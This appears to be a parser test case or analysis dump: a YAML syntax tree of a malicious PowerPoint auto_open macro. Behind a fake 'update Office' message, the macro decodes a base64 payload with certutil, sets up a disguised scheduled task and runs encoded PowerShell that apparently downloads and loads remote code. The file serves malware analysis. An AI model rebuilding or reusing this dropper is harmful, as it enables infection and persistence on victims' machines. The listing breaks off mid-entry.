@@ -1,0 +1,1133 @@
+case: 061e17f3b2fd4a4dce1bf4f8a31198273f1abc47c32456d06fd5997ea4363578
+modules:
+- path: scripts/ppt/vbaProject.bin/Module1.bas
+  ast:
+    items:
+    - type: attribute
+      line: 1
+      name: VB_Name
+      value: '"Module1"'
+    - type: procedure
+      procedure:
+        line: 2
+        end_line: 32
+        name: auto_open
+        kind: sub
+        visibility: default
+        is_static: false
+        parameters: []
+        return_type: null
+        body:
+        - line: 4
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: sMessage
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+        - line: 5
+          kind:
+            type: declaration
+            visibility: default
+            keyword: dim
+            declarators:
+            - name: sTitle
+              dimensions: null
+              with_events: false
+              new: false
+              typ: String
+              value: null
+        - line: 6
+          kind:
+            type: assignment
+            target:
+              source: sMessage
+              kind:
+                type: identifier
+                name: sMessage
+            value:
+              source: '"Sorry, PowerPoint can''t read because office version is low. Please update to read."'
+              kind:
+                type: literal
+                literal: string
+                value: Sorry, PowerPoint can't read because office version is low. Please update to read.
+            set: false
+            explicit_let: false
+        - line: 7
+          kind:
+            type: assignment
+            target:
+              source: sTitle
+              kind:
+                type: identifier
+                name: sTitle
+            value:
+              source: '"Microsoft PowerPoint"'
+              kind:
+                type: literal
+                literal: string
+                value: Microsoft PowerPoint
+            set: false
+            explicit_let: false
+        - line: 8
+          kind:
+            type: call
+            callee:
+              source: MsgBox
+              kind:
+                type: identifier
+                name: MsgBox
+            args:
+            - source: sMessage
+              kind:
+                type: identifier
+                name: sMessage
+            - source: vbExclamation
+              kind:
+                type: identifier
+                name: vbExclamation
+            - source: sTitle
+              kind:
+                type: identifier
+                name: sTitle
+            explicit_call: false
+        - line: 10
+          kind:
+            type: assignment
+            target:
+              source: sBytes
+              kind:
+                type: identifier
+                name: sBytes
+            value:
+              source: '"U2V0IHNoPSBDcmVhdGVPYmplY3QoIldTY3JpcHQuU2hlbGwiKQ0KY2w9ICJjbWQgL2Mgc2NodGFza3MgL2NyZWF0ZSAvc2MgbWlud"'
+              kind:
+                type: literal
+                literal: string
+                value: U2V0IHNoPSBDcmVhdGVPYmplY3QoIldTY3JpcHQuU2hlbGwiKQ0KY2w9ICJjbWQgL2Mgc2NodGFza3MgL2NyZWF0ZSAvc2MgbWlud
+            set: false
+            explicit_let: false
+        - line: 11
+          kind:
+            type: assignment
+            target:
+              source: sBytes
+              kind:
+                type: identifier
+                name: sBytes
+            value:
+              source: sBytes & "XRlIC9tbyA1IC90biAiIk9mZmljZSBVcGRhdGV2Mi4yIiIgL3RyICIiICIgJiBXU2NyaXB0LlNjcmlwdEZ1bGxOYW1lICYgIiIiIC"
+              kind:
+                type: binary
+                operator: '&'
+                left:
+                  source: sBytes
+                  kind:
+                    type: identifier
+                    name: sBytes
+                right:
+                  source: '"XRlIC9tbyA1IC90biAiIk9mZmljZSBVcGRhdGV2Mi4yIiIgL3RyICIiICIgJiBXU2NyaXB0LlNjcmlwdEZ1bGxOYW1lICYgIiIiIC"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: XRlIC9tbyA1IC90biAiIk9mZmljZSBVcGRhdGV2Mi4yIiIgL3RyICIiICIgJiBXU2NyaXB0LlNjcmlwdEZ1bGxOYW1lICYgIiIiIC
+            set: false
+            explicit_let: false
+        - line: 12
+          kind:
+            type: assignment
+            target:
+              source: sBytes
+              kind:
+                type: identifier
+                name: sBytes
+            value:
+              source: sBytes & "9mIg0Kc2guUnVuIGNsLCAwDQpzaC5SdW4gInBPd0Vyc0hlTGwgLWVwIGJ5cGFzcyAtZW5jb2RlZENvbW1hbmQgIiJKQUIxQUhJQWJ"
+              kind:
+                type: binary
+                operator: '&'
+                left:
+                  source: sBytes
+                  kind:
+                    type: identifier
+                    name: sBytes
+                right:
+                  source: '"9mIg0Kc2guUnVuIGNsLCAwDQpzaC5SdW4gInBPd0Vyc0hlTGwgLWVwIGJ5cGFzcyAtZW5jb2RlZENvbW1hbmQgIiJKQUIxQUhJQWJ"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: 9mIg0Kc2guUnVuIGNsLCAwDQpzaC5SdW4gInBPd0Vyc0hlTGwgLWVwIGJ5cGFzcyAtZW5jb2RlZENvbW1hbmQgIiJKQUIxQUhJQWJ
+            set: false
+            explicit_let: false
+        - line: 13
+          kind:
+            type: assignment
+            target:
+              source: sBytes
+              kind:
+                type: identifier
+                name: sBytes
+            value:
+              source: sBytes & "BQTlBQ2NBYUFCMEFIUUFjQUE2QUM4QUx3Qm5BR2NBTVFBMUFEa0FNd0F1QUdNQU1RQXVBR0lBYVFCNkFDOEFaQUJ1QUM0QWNBQm9B"
+              kind:
+                type: binary
+                operator: '&'
+                left:
+                  source: sBytes
+                  kind:
+                    type: identifier
+                    name: sBytes
+                right:
+                  source: '"BQTlBQ2NBYUFCMEFIUUFjQUE2QUM4QUx3Qm5BR2NBTVFBMUFEa0FNd0F1QUdNQU1RQXVBR0lBYVFCNkFDOEFaQUJ1QUM0QWNBQm9B"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: BQTlBQ2NBYUFCMEFIUUFjQUE2QUM4QUx3Qm5BR2NBTVFBMUFEa0FNd0F1QUdNQU1RQXVBR0lBYVFCNkFDOEFaQUJ1QUM0QWNBQm9B
+            set: false
+            explicit_let: false
+        - line: 14
+          kind:
+            type: assignment
+            target:
+              source: sBytes
+              kind:
+                type: identifier
+                name: sBytes
+            value:
+              source: sBytes & "SEFBUHdCdUFHRUFiUUJsQUQwQUp3QXJBRnNBVXdCNUFITUFkQUJsQUcwQUxnQkZBRzRBZGdCcEFISUFid0J1QUcwQVpRQnVBSFFBW"
+              kind:
+                type: binary
+                operator: '&'
+                left:
+                  source: sBytes
+                  kind:
+                    type: identifier
+                    name: sBytes
+                right:
+                  source: '"SEFBUHdCdUFHRUFiUUJsQUQwQUp3QXJBRnNBVXdCNUFITUFkQUJsQUcwQUxnQkZBRzRBZGdCcEFISUFid0J1QUcwQVpRQnVBSFFBW"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: SEFBUHdCdUFHRUFiUUJsQUQwQUp3QXJBRnNBVXdCNUFITUFkQUJsQUcwQUxnQkZBRzRBZGdCcEFISUFid0J1QUcwQVpRQnVBSFFBW
+            set: false
+            explicit_let: false
+        - line: 15
+          kind:
+            type: assignment
+            target:
+              source: sBytes
+              kind:
+                type: identifier
+                name: sBytes
+            value:
+              source: sBytes & "FFBNkFEb0FUUUJoQUdNQWFBQnBBRzRBWlFCT0FHRUFiUUJsQUNzQUp3QW1BSEFBY2dCbEFHWUFhUUI0QUQwQWRBQjBBQ1lBZEFCd0"
+              kind:
+                type: binary
+                operator: '&'
+                left:
+                  source: sBytes
+                  kind:
+                    type: identifier
+                    name: sBytes
+                right:
+                  source: '"FFBNkFEb0FUUUJoQUdNQWFBQnBBRzRBWlFCT0FHRUFiUUJsQUNzQUp3QW1BSEFBY2dCbEFHWUFhUUI0QUQwQWRBQjBBQ1lBZEFCd0"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: FFBNkFEb0FUUUJoQUdNQWFBQnBBRzRBWlFCT0FHRUFiUUJsQUNzQUp3QW1BSEFBY2dCbEFHWUFhUUI0QUQwQWRBQjBBQ1lBZEFCd0
+            set: false
+            explicit_let: false
+        - line: 16
+          kind:
+            type: assignment
+            target:
+              source: sBytes
+              kind:
+                type: identifier
+                name: sBytes
+            value:
+              source: sBytes & "FEMEFKd0FyQUZzQVV3QjVBSE1BZEFCbEFHMEFMZ0JGQUc0QWRnQnBBSElBYndCdUFHMEFaUUJ1QUhRQVhRQTZBRG9BVHdCVEFGWUF"
+              kind:
+                type: binary
+                operator: '&'
+                left:
+                  source: sBytes
+                  kind:
+                    type: identifier
+                    name: sBytes
+                right:
+                  source: '"FEMEFKd0FyQUZzQVV3QjVBSE1BZEFCbEFHMEFMZ0JGQUc0QWRnQnBBSElBYndCdUFHMEFaUUJ1QUhRQVhRQTZBRG9BVHdCVEFGWUF"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: FEMEFKd0FyQUZzQVV3QjVBSE1BZEFCbEFHMEFMZ0JGQUc0QWRnQnBBSElBYndCdUFHMEFaUUJ1QUhRQVhRQTZBRG9BVHdCVEFGWUF
+            set: false
+            explicit_let: false
+        - line: 17
+          kind:
+            type: assignment
+            target:
+              source: sBytes
+              kind:
+                type: identifier
+                name: sBytes
+            value:
+              source: sBytes & "aUUJ5QUhNQWFRQnZBRzRBT3dBa0FHTUFiQUJwQUdVQWJnQjBBRDBBYmdCbEFIY0FMUUJ2QUdJQWFnQmxBR01BZEFBZ0FGTUFlUUJ6"
+              kind:
+                type: binary
+                operator: '&'
+                left:
+                  source: sBytes
+                  kind:
+                    type: identifier
+                    name: sBytes
+                right:
+                  source: '"aUUJ5QUhNQWFRQnZBRzRBT3dBa0FHTUFiQUJwQUdVQWJnQjBBRDBBYmdCbEFIY0FMUUJ2QUdJQWFnQmxBR01BZEFBZ0FGTUFlUUJ6"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: aUUJ5QUhNQWFRQnZBRzRBT3dBa0FHTUFiQUJwQUdVQWJnQjBBRDBBYmdCbEFIY0FMUUJ2QUdJQWFnQmxBR01BZEFBZ0FGTUFlUUJ6
+            set: false
+            explicit_let: false
+        - line: 18
+          kind:
+            type: assignment
+            target:
+              source: sBytes
+              kind:
+                type: identifier
+                name: sBytes
+            value:
+              source: sBytes & "QUhRQVpRQnRBQzRBVGdCbEFIUUFMZ0JYQUdVQVlnQkRBR3dBYVFCbEFHNEFkQUE3QUNRQWNnQmxBSEFBUFFBa0FHTUFiQUJwQUdVQ"
+              kind:
+                type: binary
+                operator: '&'
+                left:
+                  source: sBytes
+                  kind:
+                    type: identifier
+                    name: sBytes
+                right:
+                  source: '"QUhRQVpRQnRBQzRBVGdCbEFIUUFMZ0JYQUdVQVlnQkRBR3dBYVFCbEFHNEFkQUE3QUNRQWNnQmxBSEFBUFFBa0FHTUFiQUJwQUdVQ"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: QUhRQVpRQnRBQzRBVGdCbEFIUUFMZ0JYQUdVQVlnQkRBR3dBYVFCbEFHNEFkQUE3QUNRQWNnQmxBSEFBUFFBa0FHTUFiQUJwQUdVQ
+            set: false
+            explicit_let: false
+        - line: 19
+          kind:
+            type: assignment
+            target:
+              source: sBytes
+              kind:
+                type: identifier
+                name: sBytes
+            value:
+              source: sBytes & "WJnQjBBQzRBUkFCdkFIY0FiZ0JzQUc4QVlRQmtBRk1BZEFCeUFHa0FiZ0JuQUNnQUpBQjFBSElBYkFBcEFEc0FKQUJpQUhVQVpnQT"
+              kind:
+                type: binary
+                operator: '&'
+                left:
+                  source: sBytes
+                  kind:
+                    type: identifier
+                    name: sBytes
+                right:
+                  source: '"WJnQjBBQzRBUkFCdkFIY0FiZ0JzQUc4QVlRQmtBRk1BZEFCeUFHa0FiZ0JuQUNnQUpBQjFBSElBYkFBcEFEc0FKQUJpQUhVQVpnQT"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: WJnQjBBQzRBUkFCdkFIY0FiZ0JzQUc4QVlRQmtBRk1BZEFCeUFHa0FiZ0JuQUNnQUpBQjFBSElBYkFBcEFEc0FKQUJpQUhVQVpnQT
+            set: false
+            explicit_let: false
+        - line: 20
+          kind:
+            type: assignment
+            target:
+              source: sBytes
+              kind:
+                type: identifier
+                name: sBytes
+            value:
+              source: sBytes & "lBRnNBUXdCdkFHNEFkZ0JsQUhJQWRBQmRBRG9BT2dCR0FISUFid0J0QUVJQVlRQnpBR1VBTmdBMEFGTUFkQUJ5QUdrQWJnQm5BQ2d"
+              kind:
+                type: binary
+                operator: '&'
+                left:
+                  source: sBytes
+                  kind:
+                    type: identifier
+                    name: sBytes
+                right:
+                  source: '"lBRnNBUXdCdkFHNEFkZ0JsQUhJQWRBQmRBRG9BT2dCR0FISUFid0J0QUVJQVlRQnpBR1VBTmdBMEFGTUFkQUJ5QUdrQWJnQm5BQ2d"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: lBRnNBUXdCdkFHNEFkZ0JsQUhJQWRBQmRBRG9BT2dCR0FISUFid0J0QUVJQVlRQnpBR1VBTmdBMEFGTUFkQUJ5QUdrQWJnQm5BQ2d
+            set: false
+            explicit_let: false
+        - line: 21
+          kind:
+            type: assignment
+            target:
+              source: sBytes
+              kind:
+                type: identifier
+                name: sBytes
+            value:
+              source: sBytes & "BSkFCeUFHVUFjQUFwQURzQUpBQmlBR2tBYmdBOUFGc0FVd0I1QUhNQWRBQmxBRzBBTGdCU0FHVUFaZ0JzQUdVQVl3QjBBR2tBYndC"
+              kind:
+                type: binary
+                operator: '&'
+                left:
+                  source: sBytes
+                  kind:
+                    type: identifier
+                    name: sBytes
+                right:
+                  source: '"BSkFCeUFHVUFjQUFwQURzQUpBQmlBR2tBYmdBOUFGc0FVd0I1QUhNQWRBQmxBRzBBTGdCU0FHVUFaZ0JzQUdVQVl3QjBBR2tBYndC"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: BSkFCeUFHVUFjQUFwQURzQUpBQmlBR2tBYmdBOUFGc0FVd0I1QUhNQWRBQmxBRzBBTGdCU0FHVUFaZ0JzQUdVQVl3QjBBR2tBYndC
+            set: false
+            explicit_let: false
+        - line: 22
+          kind:
+            type: assignment
+            target:
+              source: sBytes
+              kind:
+                type: identifier
+                name: sBytes
+            value:
+              source: sBytes & "dUFDNEFRUUJ6QUhNQVpRQnRBR0lBYkFCNUFGMEFPZ0E2QUV3QWJ3QmhBR1FBS0FBa0FHSUFkUUJtQUNrQU93QWtBR1VBY0FBOUFDU"
+              kind:
+                type: binary
+                operator: '&'
+                left:
+                  source: sBytes
+                  kind:
+                    type: identifier
+                    name: sBytes
+                right:
+                  source: '"dUFDNEFRUUJ6QUhNQVpRQnRBR0lBYkFCNUFGMEFPZ0E2QUV3QWJ3QmhBR1FBS0FBa0FHSUFkUUJtQUNrQU93QWtBR1VBY0FBOUFDU"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: dUFDNEFRUUJ6QUhNQVpRQnRBR0lBYkFCNUFGMEFPZ0E2QUV3QWJ3QmhBR1FBS0FBa0FHSUFkUUJtQUNrQU93QWtBR1VBY0FBOUFDU
+            set: false
+            explicit_let: false
+        - line: 23
+          kind:
+            type: assignment
+            target:
+              source: sBytes
+              kind:
+                type: identifier
+                name: sBytes
+            value:
+              source: sBytes & "UFZZ0JwQUc0QUxnQkZBRzRBZEFCeUFIa0FVQUJ2QUdrQWJnQjBBRHNBSkFCbEFIQUFMZ0JVQUc4QVV3QjBBSElBYVFCdUFHY0FLQU"
+              kind:
+                type: binary
+                operator: '&'
+                left:
+                  source: sBytes
+                  kind:
+                    type: identifier
+                    name: sBytes
+                right:
+                  source: '"UFZZ0JwQUc0QUxnQkZBRzRBZEFCeUFIa0FVQUJ2QUdrQWJnQjBBRHNBSkFCbEFIQUFMZ0JVQUc4QVV3QjBBSElBYVFCdUFHY0FLQU"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: UFZZ0JwQUc0QUxnQkZBRzRBZEFCeUFIa0FVQUJ2QUdrQWJnQjBBRHNBSkFCbEFIQUFMZ0JVQUc4QVV3QjBBSElBYVFCdUFHY0FLQU
+            set: false
+            explicit_let: false
+        - line: 24
+          kind:
+            type: assignment
+            target:
+              source: sBytes
+              kind:
+                type: identifier
+                name: sBytes
+            value:
+              source: sBytes & "FwQURzQUpBQmxBSEFBTGdCSkFHNEFkZ0J2QUdzQVpRQW9BQ1FBYmdCMUFHd0FiQUFzQUNRQWJnQjFBR3dBYkFBcEFEc0EiIiIsIDA"
+              kind:
+                type: binary
+                operator: '&'
+                left:
+                  source: sBytes
+                  kind:
+                    type: identifier
+                    name: sBytes
+                right:
+                  source: '"FwQURzQUpBQmxBSEFBTGdCSkFHNEFkZ0J2QUdzQVpRQW9BQ1FBYmdCMUFHd0FiQUFzQUNRQWJnQjFBR3dBYkFBcEFEc0EiIiIsIDA"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: FwQURzQUpBQmxBSEFBTGdCSkFHNEFkZ0J2QUdzQVpRQW9BQ1FBYmdCMUFHd0FiQUFzQUNRQWJnQjFBR3dBYkFBcEFEc0EiIiIsIDA
+            set: false
+            explicit_let: false
+        - line: 26
+          kind:
+            type: assignment
+            target:
+              source: sCmdLine
+              kind:
+                type: identifier
+                name: sCmdLine
+            value:
+              source: '"cmd /c echo " & sBytes & "> %TMP%\oup.dat && Certutil -decode %TMP%\oup.dat %LOCALAPPDATA%\Microsoft\Office\oup.vbs"'
+              kind:
+                type: binary
+                operator: '&'
+                left:
+                  source: '"cmd /c echo " & sBytes'
+                  kind:
+                    type: binary
+                    operator: '&'
+                    left:
+                      source: '"cmd /c echo "'
+                      kind:
+                        type: literal
+                        literal: string
+                        value: 'cmd /c echo '
+                    right:
+                      source: sBytes
+                      kind:
+                        type: identifier
+                        name: sBytes
+                right:
+                  source: '"> %TMP%\oup.dat && Certutil -decode %TMP%\oup.dat %LOCALAPPDATA%\Microsoft\Office\oup.vbs"'
+                  kind:
+                    type: literal
+                    literal: string
+                    value: '> %TMP%\oup.dat && Certutil -decode %TMP%\oup.dat %LOCALAPPDATA%\Microsoft\Office\oup.vbs'
+            set: false
+            explicit_let: false
+        - line: 27
+          kind:
+            type: assignment
+            target:
+              source: n
+              kind:
+                type: identifier
+                name: n
+            value:
+              source: Shell(sCmdLine, vbHide)
+              kind:
+                type: call
+                callee:
+                  source: Shell
+                  kind:
+                    type: identifier
+                    name: Shell
+                args:
+                - name: null
+                  value:
+                    source: sCmdLine
+                    kind:
+                      type: identifier
+                      name: sCmdLine
+                - name: null
+                  value:
+                    source: vbHide
+                    kind:
+                      type: identifier
+                      name: vbHide
+            set: false
+            explicit_let: false
+        - line: 29
+          kind:
+            type: assignment
+            target:
+              source: sCmdLine
+              kind:
+                type: identifier
+                name: sCmdLine
+            value:
+              source: '"cmd /c ping -n 5 127.0.0.1 && %LOCALAPPDATA%\Microsoft\Office\oup.vbs"'
+              kind:
+                type: literal
+                literal: string
+                value: cmd /c ping -n 5 127.0.0.1 && %LOCALAPPDATA%\Microsoft\Office\oup.vbs
+            set: false
+            explicit_let: false
+        - line: 30
+          kind:
+            type: assignment
+            target:
+              source: n
+              kind:
+                type: identifier
+                name: n
+            value:
+              source: Shell(sCmdLine, vbHide)
+              kind:
+                type: call
+                callee:
+                  source: Shell
+                  kind:
+                    type: identifier
+                    name: Shell
+                args:
+                - name: null
+                  value:
+                    source: sCmdLine
+                    kind:
+                      type: identifier
+                      name: sCmdLine
+                - name: null
+                  value:
+                    source: vbHide
+                    kind:
+                      type: identifier
+                      name: vbHide
+            set: false
+            explicit_let: false
+    diagnostics: []
+  expressions:
+  - line: 6
+    context: assignment.target
+    expression:
+      source: sMessage
+      kind:
+        type: identifier
+        name: sMessage
+  - line: 6
+    context: assignment.value
+    expression:
+      source: '"Sorry, PowerPoint can''t read because office version is low. Please update to read."'
+      kind:
+        type: literal
+        literal: string
+        value: Sorry, PowerPoint can't read because office version is low. Please update to read.
+  - line: 7
+    context: assignment.target
+    expression:
+      source: sTitle
+      kind:
+        type: identifier
+        name: sTitle
+  - line: 7
+    context: assignment.value
+    expression:
+      source: '"Microsoft PowerPoint"'
+      kind:
+        type: literal
+        literal: string
+        value: Microsoft PowerPoint
+  - line: 8
+    context: call.callee
+    expression:
+      source: MsgBox
+      kind:
+        type: identifier
+        name: MsgBox
+  - line: 8
+    context: call.arg
+    expression:
+      source: sMessage
+      kind:
+        type: identifier
+        name: sMessage
+  - line: 8
+    context: call.arg
+    expression:
+      source: vbExclamation
+      kind:
+        type: identifier
+        name: vbExclamation
+  - line: 8
+    context: call.arg
+    expression:
+      source: sTitle
+      kind:
+        type: identifier
+        name: sTitle
+  - line: 10
+    context: assignment.target
+    expression:
+      source: sBytes
+      kind:
+        type: identifier
+        name: sBytes
+  - line: 10
+    context: assignment.value
+    expression:
+      source: '"U2V0IHNoPSBDcmVhdGVPYmplY3QoIldTY3JpcHQuU2hlbGwiKQ0KY2w9ICJjbWQgL2Mgc2NodGFza3MgL2NyZWF0ZSAvc2MgbWlud"'
+      kind:
+        type: literal
+        literal: string
+        value: U2V0IHNoPSBDcmVhdGVPYmplY3QoIldTY3JpcHQuU2hlbGwiKQ0KY2w9ICJjbWQgL2Mgc2NodGFza3MgL2NyZWF0ZSAvc2MgbWlud
+  - line: 11
+    context: assignment.target
+    expression:
+      source: sBytes
+      kind:
+        type: identifier
+        name: sBytes
+  - line: 11
+    context: assignment.value
+    expression:
+      source: sBytes & "XRlIC9tbyA1IC90biAiIk9mZmljZSBVcGRhdGV2Mi4yIiIgL3RyICIiICIgJiBXU2NyaXB0LlNjcmlwdEZ1bGxOYW1lICYgIiIiIC"
+      kind:
+        type: binary
+        operator: '&'
+        left:
+          source: sBytes
+          kind:
+            type: identifier
+            name: sBytes
+        right:
+          source: '"XRlIC9tbyA1IC90biAiIk9mZmljZSBVcGRhdGV2Mi4yIiIgL3RyICIiICIgJiBXU2NyaXB0LlNjcmlwdEZ1bGxOYW1lICYgIiIiIC"'
+          kind:
+            type: literal
+            literal: string
+            value: XRlIC9tbyA1IC90biAiIk9mZmljZSBVcGRhdGV2Mi4yIiIgL3RyICIiICIgJiBXU2NyaXB0LlNjcmlwdEZ1bGxOYW1lICYgIiIiIC
+  - line: 12
+    context: assignment.target
+    expression:
+      source: sBytes
+      kind:
+        type: identifier
+        name: sBytes
+  - line: 12
+    context: assignment.value
+    expression:
+      source: sBytes & "9mIg0Kc2guUnVuIGNsLCAwDQpzaC5SdW4gInBPd0Vyc0hlTGwgLWVwIGJ5cGFzcyAtZW5jb2RlZENvbW1hbmQgIiJKQUIxQUhJQWJ"
+      kind:
+        type: binary
+        operator: '&'
+        left:
+          source: sBytes
+          kind:
+            type: identifier
+            name: sBytes
+        right:
+          source: '"9mIg0Kc2guUnVuIGNsLCAwDQpzaC5SdW4gInBPd0Vyc0hlTGwgLWVwIGJ5cGFzcyAtZW5jb2RlZENvbW1hbmQgIiJKQUIxQUhJQWJ"'
+          kind:
+            type: literal
+            literal: string
+            value: 9mIg0Kc2guUnVuIGNsLCAwDQpzaC5SdW4gInBPd0Vyc0hlTGwgLWVwIGJ5cGFzcyAtZW5jb2RlZENvbW1hbmQgIiJKQUIxQUhJQWJ
+  - line: 13
+    context: assignment.target
+    expression:
+      source: sBytes
+      kind:
+        type: identifier
+        name: sBytes
+  - line: 13
+    context: assignment.value
+    expression:
+      source: sBytes & "BQTlBQ2NBYUFCMEFIUUFjQUE2QUM4QUx3Qm5BR2NBTVFBMUFEa0FNd0F1QUdNQU1RQXVBR0lBYVFCNkFDOEFaQUJ1QUM0QWNBQm9B"
+      kind:
+        type: binary
+        operator: '&'
+        left:
+          source: sBytes
+          kind:
+            type: identifier
+            name: sBytes
+        right:
+          source: '"BQTlBQ2NBYUFCMEFIUUFjQUE2QUM4QUx3Qm5BR2NBTVFBMUFEa0FNd0F1QUdNQU1RQXVBR0lBYVFCNkFDOEFaQUJ1QUM0QWNBQm9B"'
+          kind:
+            type: literal
+            literal: string
+            value: BQTlBQ2NBYUFCMEFIUUFjQUE2QUM4QUx3Qm5BR2NBTVFBMUFEa0FNd0F1QUdNQU1RQXVBR0lBYVFCNkFDOEFaQUJ1QUM0QWNBQm9B
+  - line: 14
+    context: assignment.target
+    expression:
+      source: sBytes
+      kind:
+        type: identifier
+        name: sBytes
+  - line: 14
+    context: assignment.value
+    expression:
+      source: sBytes & "SEFBUHdCdUFHRUFiUUJsQUQwQUp3QXJBRnNBVXdCNUFITUFkQUJsQUcwQUxnQkZBRzRBZGdCcEFISUFid0J1QUcwQVpRQnVBSFFBW"
+      kind:
+        type: binary
+        operator: '&'
+        left:
+          source: sBytes
+          kind:
+            type: identifier
+            name: sBytes
+        right:
+          source: '"SEFBUHdCdUFHRUFiUUJsQUQwQUp3QXJBRnNBVXdCNUFITUFkQUJsQUcwQUxnQkZBRzRBZGdCcEFISUFid0J1QUcwQVpRQnVBSFFBW"'
+          kind:
+            type: literal
+            literal: string
+            value: SEFBUHdCdUFHRUFiUUJsQUQwQUp3QXJBRnNBVXdCNUFITUFkQUJsQUcwQUxnQkZBRzRBZGdCcEFISUFid0J1QUcwQVpRQnVBSFFBW
+  - line: 15
+    context: assignment.target
+    expression:
+      source: sBytes
+      kind:
+        type: identifier
+        name: sBytes
+  - line: 15
+    context: assignment.value
+    expression:
+      source: sBytes & "FFBNkFEb0FUUUJoQUdNQWFBQnBBRzRBWlFCT0FHRUFiUUJsQUNzQUp3QW1BSEFBY2dCbEFHWUFhUUI0QUQwQWRBQjBBQ1lBZEFCd0"
+      kind:
+        type: binary
+        operator: '&'
+        left:
+          source: sBytes
+          kind:
+            type: identifier
+            name: sBytes
+        right:
+          source: '"FFBNkFEb0FUUUJoQUdNQWFBQnBBRzRBWlFCT0FHRUFiUUJsQUNzQUp3QW1BSEFBY2dCbEFHWUFhUUI0QUQwQWRBQjBBQ1lBZEFCd0"'
+          kind:
+            type: literal
+            literal: string
+            value: FFBNkFEb0FUUUJoQUdNQWFBQnBBRzRBWlFCT0FHRUFiUUJsQUNzQUp3QW1BSEFBY2dCbEFHWUFhUUI0QUQwQWRBQjBBQ1lBZEFCd0
+  - line: 16
+    context: assignment.target
+    expression:
+      source: sBytes
+      kind:
+        type: identifier
+        name: sBytes
+  - line: 16
+    context: assignment.value
+    expression:
+      source: sBytes & "FEMEFKd0FyQUZzQVV3QjVBSE1BZEFCbEFHMEFMZ0JGQUc0QWRnQnBBSElBYndCdUFHMEFaUUJ1QUhRQVhRQTZBRG9BVHdCVEFGWUF"
+      kind:
+        type: binary
+        operator: '&'
+        left:
+          source: sBytes
+          kind:
+            type: identifier
+            name: sBytes
+        right:
+          source: '"FEMEFKd0FyQUZzQVV3QjVBSE1BZEFCbEFHMEFMZ0JGQUc0QWRnQnBBSElBYndCdUFHMEFaUUJ1QUhRQVhRQTZBRG9BVHdCVEFGWUF"'
+          kind:
+            type: literal
+            literal: string
+            value: FEMEFKd0FyQUZzQVV3QjVBSE1BZEFCbEFHMEFMZ0JGQUc0QWRnQnBBSElBYndCdUFHMEFaUUJ1QUhRQVhRQTZBRG9BVHdCVEFGWUF
+  - line: 17
+    context: assignment.target
+    expression:
+      source: sBytes
+      kind:
+        type: identifier
+        name: sBytes
+  - line: 17
+    context: assignment.value
+    expression:
+      source: sBytes & "aUUJ5QUhNQWFRQnZBRzRBT3dBa0FHTUFiQUJwQUdVQWJnQjBBRDBBYmdCbEFIY0FMUUJ2QUdJQWFnQmxBR01BZEFBZ0FGTUFlUUJ6"
+      kind:
+        type: binary
+        operator: '&'
+        left:
+          source: sBytes
+          kind:
+            type: identifier
+            name: sBytes
+        right:
+          source: '"aUUJ5QUhNQWFRQnZBRzRBT3dBa0FHTUFiQUJwQUdVQWJnQjBBRDBBYmdCbEFIY0FMUUJ2QUdJQWFnQmxBR01BZEFBZ0FGTUFlUUJ6"'
+          kind:
+            type: literal
+            literal: string
+            value: aUUJ5QUhNQWFRQnZBRzRBT3dBa0FHTUFiQUJwQUdVQWJnQjBBRDBBYmdCbEFIY0FMUUJ2QUdJQWFnQmxBR01BZEFBZ0FGTUFlUUJ6
+  - line: 18
+    context: assignment.target
+    expression:
+      source: sBytes
+      kind:
+        type: identifier
+        name: sBytes
+  - line: 18
+    context: assignment.value
+    expression:
+      source: sBytes & "QUhRQVpRQnRBQzRBVGdCbEFIUUFMZ0JYQUdVQVlnQkRBR3dBYVFCbEFHNEFkQUE3QUNRQWNnQmxBSEFBUFFBa0FHTUFiQUJwQUdVQ"
+      kind:
+        type: binary
+        operator: '&'
+        left:
+          source: sBytes
+          kind:
+            type: identifier
+            name: sBytes
+        right:
+          source: '"QUhRQVpRQnRBQzRBVGdCbEFIUUFMZ0JYQUdVQVlnQkRBR3dBYVFCbEFHNEFkQUE3QUNRQWNnQmxBSEFBUFFBa0FHTUFiQUJwQUdVQ"'
+          kind:
+            type: literal
+            literal: string
+            value: QUhRQVpRQnRBQzRBVGdCbEFIUUFMZ0JYQUdVQVlnQkRBR3dBYVFCbEFHNEFkQUE3QUNRQWNnQmxBSEFBUFFBa0FHTUFiQUJwQUdVQ
+  - line: 19
+    context: assignment.target
+    expression:
+      source: sBytes
+      kind:
+        type: identifier
+        name: sBytes
+  - line: 19
+    context: assignment.value
+    expression:
+      source: sBytes & "WJnQjBBQzRBUkFCdkFIY0FiZ0JzQUc4QVlRQmtBRk1BZEFCeUFHa0FiZ0JuQUNnQUpBQjFBSElBYkFBcEFEc0FKQUJpQUhVQVpnQT"
+      kind:
+        type: binary
+        operator: '&'
+        left:
+          source: sBytes
+          kind:
+            type: identifier
+            name: sBytes
+        right:
+          source: '"WJnQjBBQzRBUkFCdkFIY0FiZ0JzQUc4QVlRQmtBRk1BZEFCeUFHa0FiZ0JuQUNnQUpBQjFBSElBYkFBcEFEc0FKQUJpQUhVQVpnQT"'
+          kind:
+            type: literal
+            literal: string
+            value: WJnQjBBQzRBUkFCdkFIY0FiZ0JzQUc4QVlRQmtBRk1BZEFCeUFHa0FiZ0JuQUNnQUpBQjFBSElBYkFBcEFEc0FKQUJpQUhVQVpnQT
+  - line: 20
+    context: assignment.target
+    expression:
+      source: sBytes
+      kind:
+        type: identifier
+        name: sBytes
+  - line: 20
+    context: assignment.value
+    expression:
+      source: sBytes & "lBRnNBUXdCdkFHNEFkZ0JsQUhJQWRBQmRBRG9BT2dCR0FISUFid0J0QUVJQVlRQnpBR1VBTmdBMEFGTUFkQUJ5QUdrQWJnQm5BQ2d"
